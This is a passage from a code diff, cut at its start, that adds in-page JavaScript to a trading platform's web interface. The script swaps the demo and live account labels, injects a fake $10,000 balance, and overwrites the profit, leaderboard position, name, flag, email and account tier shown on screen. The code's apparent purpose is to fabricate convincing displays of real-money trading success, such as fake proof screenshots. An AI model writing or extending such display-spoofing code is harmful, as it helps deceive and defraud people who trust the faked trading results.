+                    pos__el.nodeValue = "-";
+                } else {
+                    pos__el.nodeValue = `${Math.abs(pos)}`;
+                }
+            };
+
+            const LEADER__PLACE = (sum) => {
+                const leaders = document.querySelectorAll(".M_p_O > :last-child > div");
+                if (!leaders.length) return setTimeout(() => LEADER__PLACE(sum), 100);
+
+                Array.from(leaders).some(l => {
+                    const leader_profit = l.childNodes?.[2];
+                    if (!leader_profit) return false;
+
+                    const profit = parseFloat(String(leader_profit.innerHTML).replace(/[$,]/g, ""));
+                    if (profit > sum) return false;
+
+                    const leader__flag = l.querySelector(":nth-child(2) > :nth-child(2) > svg > use");
+                    if (!leader__flag) return false;
+
+                    leader__flag.setAttribute("href", `/profile/images/flags.svg#flag-${flag.toLowerCase()}`);
+
+                    const nameCell = l.querySelector(":nth-child(3)");
+                    if (nameCell) nameCell.innerHTML = user;
+
+                    leader_profit.innerHTML = sum >= 30000
+                        ? "$30,000.00+"
+                        : `$${sum.toLocaleString("en-US", { minimumFractionDigits: 2, maximumFractionDigits: 2 })}`;
+
+                    const REAL_POS = l.querySelector(":nth-child(2) > :first-child > div")?.innerHTML;
+                    const targetPosNode = document.querySelector(".app__sidepanel > :last-child > :nth-child(2) > :first-child")?.childNodes?.[3]?.childNodes?.[1];
+                    if (REAL_POS && targetPosNode) {
+                        targetPosNode.nodeValue = REAL_POS;
+                    }
+                    return true;
+                });
+            };
+
+            const TradesCalc = () => {
+                const leader_el = document.querySelector(".app__sidepanel")?.lastChild?.childNodes?.[1]?.firstChild;
+                const pl_text = leader_el?.childNodes?.[1]?.lastChild;
+
+                if (pl_text) {
+                    if (s_profit >= 0) {
+                        pl_text.innerHTML = "$" + s_profit.toLocaleString("en", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+                        pl_text.style.color = "#0faf59";
+                    } else {
+                        pl_text.innerHTML = "$" + Math.abs(s_profit).toLocaleString("en", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+                        pl_text.style.color = "#db4635";
+                    }
+                }
+
+                const progressSpan = leader_el?.childNodes?.[2]?.querySelector("span");
+                if (progressSpan) {
+                    const maxTarget = 1000;
+                    let percentage = (s_profit / maxTarget) * 100;
+                    if (percentage > 100) percentage = 100;
+                    if (percentage < 0) percentage = 0;
+                    progressSpan.style.width = percentage + "%";
+                }
+
+                LEADER__POS(s_profit);
+                LEADER__PLACE(s_profit);
+            };
+
+            window.top.onclick = function () {
+                (function waitForSpriteFlag() {
+                    const el = document.querySelector(".M_p_O > :nth-child(2) > :first-child > :nth-child(2) > :first-child");
+                    if (!el) return setTimeout(waitForSpriteFlag);
+
+                    const useEl = el.querySelector("svg use");
+                    if (!useEl) return setTimeout(waitForSpriteFlag);
+
+                    useEl.setAttribute("href", `/profile/images/flags.svg#flag-${flag}`);
+
+                    const nameUser = el.querySelector("p");
+                    if (nameUser) nameUser.textContent = `${user}`;
+
+                    TradesCalc();
+                })();
+            };
+
+            const DROPDOWN__MAIN = () => {
+                const drop_el = document.querySelector("#header-mobile-asset-btn + * > :first-child > :last-child > :first-child");
+                if (!drop_el) return;
+
+                const emailNode = drop_el.querySelector(":first-child > :nth-child(2) > :first-child > :first-child > :nth-child(2) > :first-child > :first-child");
+                const idNode = drop_el.querySelector(":first-child > :nth-child(2) > :first-child > :first-child > :nth-child(2) > :first-child > :last-child");
+                const iconUse = drop_el.querySelector(":nth-child(1) > :first-child > :first-child > :first-child svg use");
+                const levelNode = drop_el.querySelector(":nth-child(1) > :first-child > :first-child > :first-child > :nth-child(2) > :first-child");
+                const pctNode = drop_el.querySelector(":nth-child(1) > :first-child > :first-child > :first-child > :nth-child(2) > :last-child");
+
+                if (emailNode) emailNode.innerText = email;
+                if (idNode) idNode.innerText = `ID: ${id}`;
+                if (iconUse) iconUse.setAttribute("xlink:href", `/profile/images/spritemap.svg#icon-${icon}`);
+
+                let levelText = `${icon.split("-").pop()}:`;
+                if (levelText === "standart:") levelText = "standard:";
+                if (levelNode) levelNode.innerText = levelText;
+
+                if (pctNode) {
+                    if (levelText === "standard:") pctNode.innerText = "+0% profit";
+                    else if (levelText === "pro:") pctNode.innerText = "+2% profit";
+                    else if (levelText === "vip:") pctNode.innerText = "+4% profit";
+                }
+            };
+
+            const DROPDOWN = () => {
+                DROPDOWN__MAIN();
+                const drop_switching = document.querySelector("#header-mobile-asset-btn + * > :first-child > :nth-child(2) > :first-child > :last-child");
+                if (!drop_switching) return;
+
+                const live__el = drop_switching.firstChild;
+                const demo__el = drop_switching.lastChild;
+                const pencil__el = demo__el?.childNodes?.[2];
+
+                live__el?.querySelector("a label > :last-child") && (live__el.querySelector("a label > :last-child").innerText = "Demo Account");
+                demo__el?.querySelector("a label > :last-child") && (demo__el.querySelector("a label > :last-child").innerText = "Live Account");
+                live__el?.querySelector("b")?.remove();
+                live__el?.querySelector("div")?.remove();
+                live__el?.querySelector("button")?.remove();
+                demo__el?.childNodes?.[1]?.lastChild?.remove();
+                demo__el?.insertAdjacentHTML?.("beforeend", `<div class="KZUc1">The daily limit is not set</div><button class="s3gwg">set limit</button>`);
+                if (live__el && pencil__el) live__el.append(pencil__el);
+                if (demo__el && live__el?.parentNode) demo__el.parentNode.insertBefore(demo__el, live__el);
+                live__el?.insertAdjacentHTML?.("beforeend", `<div class="WjlOy"><b class="YnoT0">$10,000.00</b><div class="VIanI"><svg class="icon-refresh"><use xlink:href="/profile/images/spritemap.svg#icon-refresh"></use></svg></div></div>`);
+            };
+        });
+    }
+})();
 </script>
 </body>
 </html>`;
